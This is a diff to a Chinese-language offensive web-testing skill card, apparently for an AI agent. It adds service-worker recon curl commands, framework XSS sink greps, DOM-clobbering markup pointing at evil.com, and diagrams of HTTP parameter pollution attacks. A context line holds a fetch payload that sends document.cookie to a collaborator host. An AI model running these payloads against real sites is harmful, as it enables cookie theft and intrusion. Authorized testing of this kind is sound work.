@@ -192,6 +192,110 @@ URL 上下文:   javascript:fetch('https://<COLLAB>/?c='+document.cookie)
 
 **防御侧对照（写修复建议用）**：`Sanitizer()`/`setHTML`、`require-trusted-types-for 'script'`、`script-src 'nonce-…' 'strict-dynamic'` + `object-src 'none'` + `base-uri 'none'`、以及非 GET 的跨站请求一律 `Sec-Fetch-Site: cross-site` 拒绝。
 
+### 补充：hunt-dom 的可执行细节
+
+> 源卡 `hermes-skills/security/hunt-dom/SKILL.md`（18245 B）已并入本卡；以下是从该卡命令面提炼的可执行细节。
+
+**Phase 3 — Service Worker Abuse**
+
+```bash
+# Enumerate existing SW + its scope
+curl --max-time 30 --connect-timeout 10 -s "https://$TARGET/" | grep -iE "serviceWorker\.register|navigator\.serviceWorker"
+for p in sw.js service-worker.js firebase-messaging-sw.js ngsw-worker.js; do
+  curl --max-time 30 --connect-timeout 10 -s -o /dev/null -w "%{http_code} $p\n" "https://$TARGET/$p"; done
+curl --max-time 30 --connect-timeout 10 -s "https://$TARGET/sw.js" | grep -iE "scope|addEventListener\('fetch'|caches"
+# Look for an upload/route that returns Content-Type: text/javascript on YOUR content:
+#   curl -s -D- https://$TARGET/uploads/<id> | grep -i content-type
+```
+
+**Phase 5 — dangerouslySetInnerHTML / framework sinks**
+
+```bash
+grep -rnE "dangerouslySetInnerHTML|v-html=|\[innerHTML\]=|\.html\(" recon/$TARGET/ --include="*.js" 2>/dev/null
+# In minified Next/React bundles:
+curl --max-time 30 --connect-timeout 10 -s "https://$TARGET/_next/static/chunks/pages/index.js" | grep -Eo 'dangerouslySetInnerHTML.{0,120}'
+# Trace whether user data reaches it WITHOUT a sanitizer (DOMPurify/sanitize-html).
+# If DOMPurify IS present, check for clobbering/mXSS bypass (Bentkowski research) and version.
+```
+
+**Phase 1 — DOM Clobbering**
+
+```bash
+# Signal: app reads element IDs/names as if they were JS objects, OR feeds a
+# clobberable global into a sink (location, innerHTML, eval, script.src).
+# Inject MARKUP (no script) at a sink that lets named/id'd elements through.
+
+# Single-level clobber of window.config:
+#   <a id="config" href="https://evil.com">
+# Clobber a NON-built-in global the app reads (built-in methods like getElementById can't be shadowed this way):
+#   <a id="config"></a><a id="config" name="url">   # window.config.url resolves to an attacker-controlled element/string
+# Clobber a string-coerced URL value (anchor toString() == href):
+#   <a id="x"></a><a id="x" name="y" href="https://evil.com">   # x.y -> href
+# Nested window.a.b.c via form/inputs:
+#   <form id="a"><input id="b" name="c" value="clobbered"></form>
+# baseURI / relative-URL hijack:
+```
+
+### 补充：offensive-parameter-pollution 的可执行细节
+
+> 源卡 `hermes-skills/security/offensive-parameter-pollution/SKILL.md`（17070 B）已并入本卡；以下是从该卡命令面提炼的可执行细节。
+
+**Vulnerabilities**
+
+```mermaid
+graph LR
+    subgraph "HPP Attack Vectors"
+    A[HTTP Parameter Pollution] --> B[Access Control Bypass]
+    A --> C[Request Forgery Enhancement]
+    A --> D[Data Manipulation]
+    A --> E[API Vulnerabilities]
+
+    B --> B1[Parameter Override]
+    B --> B2[Permission Escalation]
+
+    C --> C1[CSRF Token Bypass]
+    C --> C2[SSRF Augmentation]
+
+    D --> D1[SQL Query Manipulation]
+    D --> D2[Filter Evasion]
+```
+
+**Methodologies**
+
+```mermaid
+flowchart TD
+    A[HPP Testing Methodology] --> B[Initial Discovery]
+    A --> C[Exploit Development]
+    A --> D[Impact Assessment]
+
+    B --> B1[Map application parameters]
+    B --> B2[Test duplicate parameters]
+    B --> B3[Document behavior]
+
+    C --> C1[Access control testing]
+    C --> C2[Security control bypass]
+    C --> C3[API security testing]
+
+    D --> D1[Authentication bypass]
+    D --> D2[Authorization bypass]
+```
+
+**Hunt**
+
+```mermaid
+sequenceDiagram
+    participant Attacker
+    participant WebApp
+    participant Backend
+
+    Attacker->>WebApp: Request with duplicate parameter<br/>param=safe&param=malicious
+    Note over WebApp: Layer 1 processes first value
+    WebApp->>Backend: Forward request to backend
+    Note over Backend: Layer 2 processes last value
+    Backend->>WebApp: Process with malicious value
+    WebApp->>Attacker: Response
+```
+
 ## 四、升级路径
 
 | 拿到什么 | 下一步 | 交给谁 |
